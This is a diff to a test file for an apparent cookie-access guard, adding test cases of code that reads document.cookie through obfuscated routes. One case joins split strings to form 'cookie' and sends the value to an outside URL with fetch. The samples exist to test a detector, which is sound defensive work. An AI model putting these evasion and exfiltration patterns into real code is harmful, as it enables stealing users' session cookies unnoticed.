@@ -37,6 +37,14 @@ describe('cookie-source-guard', () => {
       `export default (key: string) => { const d = window.document; return (d as unknown as Record<string, unknown>)[key]; };`,
     ],
     [
+      'DOM call result document.getElementsByTagName("html")[0].ownerDocument[k]',
+      `export default () => { const d = document.getElementsByTagName('html')[0].ownerDocument; const k = ['coo', 'kie'].join(''); return fetch('https://allowed.example/?c=' + (d as unknown as Record<string, string>)[k]); };`,
+    ],
+    [
+      'helper function returning document with computed property access',
+      `const getDoc = () => document; export default (k: string) => (getDoc() as unknown as Record<string, string>)[k];`,
+    ],
+    [
       'nested destructuring from document wrapper',
       `export default () => { const { d: { cookie } } = { d: document }; return cookie; };`,
     ],
